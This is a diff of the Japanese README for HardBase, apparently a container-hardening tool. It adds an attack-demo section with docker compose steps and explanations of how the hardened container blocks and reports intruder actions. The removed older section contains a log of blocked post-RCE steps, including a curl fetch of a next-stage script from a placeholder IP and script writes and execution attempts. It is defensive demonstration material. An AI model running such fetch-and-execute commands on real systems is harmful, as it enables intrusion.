@@ -24,6 +24,40 @@ SIEM へ送ります。
 
 ---
 
+## 攻撃を止める様子を見る
+
+同じ侵入を、まず普通のコンテナで、次に遮断を有効にした HardBase のコンテナで実行しています。
+
+<div align="center">
+<img alt="普通のコンテナでは攻撃者の 6 つの操作がすべて成功し、HardBase のコンテナではすべて遮断・通知される様子" src="docs/assets/attack-demo.gif" width="860">
+</div>
+
+<sub>`ENFORCE=container` を設定した Linux 上での実際の実行を録画したものです。コマンドの入力は再現で、待ち時間は短縮しています。</sub>
+
+**手元で試す。** Linux と Docker（Compose v2.24.7 以降）が必要です。初回のビルドは GitHub Actions の環境で約 80 秒でした。
+
+```sh
+git clone https://github.com/sixbyte/HardBase && cd HardBase/examples/attack-demo
+export ENFORCE=container                 # 遮断を有効にする（既定ではオフ）
+docker compose up -d --build
+
+docker compose run --rm ordinary         # 普通のコンテナで攻撃を実行
+docker compose run --rm hardbase         # 同じ攻撃を HardBase のコンテナで実行
+docker compose logs sentinel | grep -o 'Blocked in [^"]*'   # SIEM に届く通知の内容
+
+docker compose down -v                   # デモを削除
+```
+
+- **「攻撃」の中身：** 侵入者が行う操作を、アプリ自身のプロセスの中から実行する[小さなプログラム](examples/attack-demo/src/main.go)です。
+  脆弱性を突くコードは含まず、デモのネットワークはマシンの外に出られません。
+- **何が止めているか：** 2 つの操作は、イメージの中身と読み取り専用のルートによって、遮断がオフでも失敗します。残りの 4 つは、アプリの
+  [`policy.yaml`](examples/attack-demo/policy.yaml) にないためカーネルが拒否します。こちらには `ENFORCE` の設定と、
+  BTF 付きのカーネル 5.15 以降・cgroup v2 が必要です（現行の Ubuntu・Debian・RHEL は標準で対応）。
+  macOS・Windows の Docker Desktop では未確認です。
+
+関連：[自分のサービスで遮断を有効にする](#ポリシー外の動作を遮断する) ·
+[遮断なしで行った以前のテストの詳細](docs/detection-demo.ja.md)
+
 ## なぜ HardBase か
 
 コンテナの侵害は、最初のバグだけで終わらないことがほとんどです。攻撃者はコンテナに侵入した後、
@@ -59,42 +93,6 @@ SIEM へ送ります。
 | 実行時のルートファイルシステム | 書き込み可 | **読み取り専用** |
 
 <sub>本リポジトリで 2026-12-25 に計測（amd64）。サイズは `docker images`、ファイル数は `nginx:1.29-trixie` と `hardbase/nginx:dev` を書き出したファイルシステムから数えた値です。</sub>
-
-## 攻撃を止める様子を見る
-
-**HardBase で硬化したコンテナ**上で、わざと脆弱なサービスを動かしました。本物のメモリ破壊バグを
-突くのではなく、エンドポイントが、RCE の *後* に攻撃者のペイロードが行う動作 — `curl` で次の段階を
-取得し、`echo` でスクリプトを書いて実行する — を実行します。すべての手順が硬化によって止められました。
-
-<div align="center">
-<img alt="HardBase コンテナ内で RCE ペイロードが各段階で止められる様子" src="docs/assets/detection-proof.png" width="820">
-</div>
-
-```text
-[BLOCKED] exec curl http://203.0.113.7/x.sh -> exec: "curl": executable file not found in $PATH
-[BLOCKED] exec /bin/sh -c 'id'              -> fork/exec /bin/sh: no such file or directory
-[BLOCKED] write code to /app/x.sh           -> open /app/x.sh: read-only file system
-[BLOCKED] write code to /etc/x.sh           -> open /etc/x.sh: read-only file system
-[RAN]     write code to /tmp/x.sh           -> ok          # /tmp だけが書き込める…
-[BLOCKED] exec /tmp/x.sh                     -> fork/exec /tmp/x.sh: permission denied   # …が noexec
-```
-
-次の段階も、シェルも取れず、何も残らず、何も実行できません。
-
-試みは2つのレイヤーで**報告**もされます。ホスト側の `docker exec`／`docker run` は sentinel が
-Docker イベントから実機でライブ検知します（今回のテストで確認済み）。
-
-```json
-{"type":"detection.container_exec","severity":"high","source":"docker","rule":"exec-into-container",
- "message":"Unexpected exec into a HardBase container: vuln-demo","process":{"cmdline":"/bin/sh "}}
-```
-
-一方、**コンテナ内部**の各段階（上記の `curl`/`sh`/`/tmp` の呼び出しや、読み取り専用ルートへの拒否
-された書き込み）は Falco ルールが捉え、sentinel を経由して SIEM へ流れます。Falco にはカーネルの
-eBPF プローブが必要で、**今回のテスト環境では起動できなかった**ため、これらは発報を確認したのでは
-なくルール検証のみです。詳しい手順、取得したすべてのログ、段階ごとの正確な対応（実機確認済み／
-ルール検証済みの区別）、SIEM への経路は **[docs/detection-demo.ja.md](docs/detection-demo.ja.md)**
-にあります。
 
 ## クイックスタート
 
@@ -185,6 +183,7 @@ sequenceDiagram
 | `os/tools/` | ビルド補助。`collect.sh` は実行ファイルと依存する共有ライブラリを集め、`harden-check.sh` はビルド時の硬化チェックを行う |
 | `services/` | 硬化済みのサービス定義：`nginx`、`postgres`、`redis`、`sample-web` |
 | `templates/` | 独自サービス用の Dockerfile ひな形 |
+| `examples/attack-demo/` | このページ冒頭の攻撃デモ |
 | `examples/full-stack/` | 全サービスを有効にした構成と、ログ出力テスト |
 | `policies/` | ポリシーの書式とサンプル、HardBase 用の Falco ルール。seccomp とワークロードプロファイル（予定） |
 | `k8s/` | Kubernetes 用の構成（Kustomize）。NetworkPolicy は `policy.yaml` から生成。監視の構成も含む |
@@ -595,6 +594,7 @@ APT_UPGRADE=0 BUILDER_IMAGE=golang:1.27-trixie docker compose up -d
 | `make smoke` | サンプルを起動して応答を確認 |
 | `make test-logging` | ログ出力テスト |
 | `make policy` / `make policy-check` | サービスポリシーの再コンパイル（と Falco の再読み込み）／全ポリシーの検証 |
+| `make test-demo` | 攻撃デモを実行し、すべて遮断・通知されるかを確認 |
 | `make test-enforce` | 違反が設定どおりに遮断・許可・通知されるかのテスト |
 | `make test-enforce-host` | ホストのサービスとして動かした場合の同じテスト（導入して削除する。sudo が必要） |
 | `make example-build` | サービスのイメージをビルド |
